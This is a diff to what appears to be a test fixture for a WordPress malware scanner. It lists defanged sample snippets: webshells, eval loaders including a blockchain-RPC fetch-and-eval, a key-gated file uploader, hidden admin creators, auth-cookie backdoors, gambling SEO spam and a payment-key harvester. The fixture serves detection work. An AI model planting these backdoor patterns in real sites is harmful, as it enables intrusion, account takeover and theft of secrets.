@@ -12,6 +12,7 @@ $p = 'public_html/wp-content/plugins/zz-sample/';
 $S = [
     'request_to_exec_oneliner' => [$u . 'a.php', '<?php if (false) { @sys~tem($_REQ~UEST[c]); }', 'critical'],
     'seo_gambling_doorway' => ['public_html/d.html', '<title>Situs Slot Gacor</title><a>daftar</a> login maxwin', 'medium'],
+    'seo_gambling_hidden_links' => ['public_html/h.html', '<div style="display:none"><a href="https://ex.test/1">situs toto</a> <a href="https://ex.test/2">togel</a></div>', 'medium'],
     'seo_gambling_stuffed' => ['public_html/s.html', '<p>gacor maxwin sbobet</p>', 'medium'],
     'seo_cloaking' => [$u . 'c.php', '<?php if (false && strpos($_SERVER["HTTP_USER_AGENT"], "googlebot")) { echo file_get_contents("http://x.invalid/"); }', 'medium'],
     'shell_self_tail_decompress' => [$u . 't.php', '<?php if (false) { ev~al($g(substr($f(__FILE__), -100))); }', 'critical'],
@@ -26,6 +27,9 @@ $S = [
     'upload_backdoor_gifmask' => [$u . 'm.php', '<?php echo "\\x47\\x49\\x46\\x38\\x39\\x61";', 'critical'],
     'auth_cookie_from_request' => [$u . 'l.php', '<?php if (false) { $t = $_GET["t"]; $m = get_user_meta(1, "t"); wp_set_auth~_cookie(1); }', 'critical'],
     'auth_cookie_in_dropin' => ['public_html/wp-content/mu-plugins/zz.php', '<?php if (false) { wp_set_current~_user(1); }', 'critical'],
+    'blockchain_payload_eval' => [$p . 'c.php', '<?php if (false) { $r = wp_remote_post("https://bsc-testnet-rpc.public~node.com"); ev~al($r); }', 'critical'],
+    'key_gated_uploader' => [$u . 'kg.php', '<?php if ($_REQUEST["k"] === "Nx574di") { move_uploaded~_file($_FILES["f"]["tmp_name"], $_FILES["f"]["name"]); }', 'critical'],
+    'dropin_decrypt_eval' => ['public_html/wp-content/db.php', '<?php if (false) { ev~al(openssl_decr~ypt($d, "aes-128-cbc", $k)); }', 'critical'],
     'admin_creator' => [$u . 'n.php', '<?php if (false) { wp_create~_user("zz", $p); $r = "administrator"; }', 'critical'],
     'role_injection' => [$p . 'o.php', '<?php if (false) { add_ro~le("cache_sync", "x", ["edit_users" => true]); }', 'high'],
     'payment_key_harvest' => [$u . 'q.php', '<?php if (false) { $a = [STRIPE_SECRET, AWS_SECRET_ACCESS_KEY]; curl_ex~ec($c); }', 'critical'],
